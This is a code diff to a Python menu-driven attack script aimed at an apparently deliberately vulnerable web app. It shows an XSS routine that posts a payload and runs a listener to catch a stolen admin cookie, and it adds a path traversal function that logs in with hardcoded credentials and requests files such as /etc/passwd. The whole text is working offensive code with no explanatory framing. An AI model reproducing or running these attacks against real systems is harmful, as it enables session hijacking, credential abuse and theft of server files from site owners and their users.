@@ -23,7 +23,7 @@ class StealHandler(BaseHTTPRequestHandler):
 def run_listener():
     print("[*] Listening for stolen cookies on http://0.0.0.0:8000/log?cookie=...")
     server = HTTPServer(("0.0.0.0", 8000), StealHandler)
-    server.timeout = 120  # 2-minute timeout
+    server.timeout = 120
     while cookie_received is None:
         server.handle_request()
 
@@ -61,7 +61,6 @@ def xss_attack():
     print("[*] Submitting XSS payload...")
     session.post(f"{target}/report.php", data={"report": payload})
 
-    # Start listener thread
     listener_thread = threading.Thread(target=run_listener)
     listener_thread.start()
 
@@ -73,20 +72,52 @@ def xss_attack():
     else:
         print("[⏰] Timeout — no cookie received.")
 
+# === Path Traversal Attack ===
+def path_traversal_attack():
+    print("\n[*] Path Traversal Mode")
+
+    # Log in as alice to get a valid session
+    session = requests.Session()
+    login_response = session.post(f"{target}/index.php", data={"username": "alice", "password": "wonderland"})
+
+    if "Welcome" not in login_response.text:
+        print("[-] Login failed. Cannot proceed with path traversal.")
+        return
+    else:
+        print("[*] Logged in as alice.")
+
+    payload = input("Enter file path to attempt traversal (e.g. ../../../../etc/passwd): ")
+    encoded_payload = urllib.parse.quote(payload)
+    url = f"{target}/note.php?note={encoded_payload}"
+
+    print(f"[*] Sending authenticated request to: {url}")
+    r = session.get(url)
+
+    if r.status_code == 200 and "Note not found" not in r.text:
+        print("[+] Possible Path Traversal Success:")
+        print(r.text)
+    else:
+        print("[-] Path traversal failed or blocked.")
+
+
+
 # === Main menu ===
 def menu():
     while True:
         print("\nWhat attack do you want to perform?")
         print("1. SQL Injection (bypass login)")
         print("2. XSS (steal admin cookie)")
-        print("3. Quit")
-        choice = input("Enter 1, 2 or 3: ").strip()
+        print("3. Path Traversal")
+        print("4. Quit")
+        choice = input("Enter 1, 2, 3 or 4: ").strip()
 
         if choice == "1":
             sqli_attack()
         elif choice == "2":
             xss_attack()
         elif choice == "3":
+            path_traversal_attack()
+        elif choice == "4":
             print("Exiting.")
             break
         else:
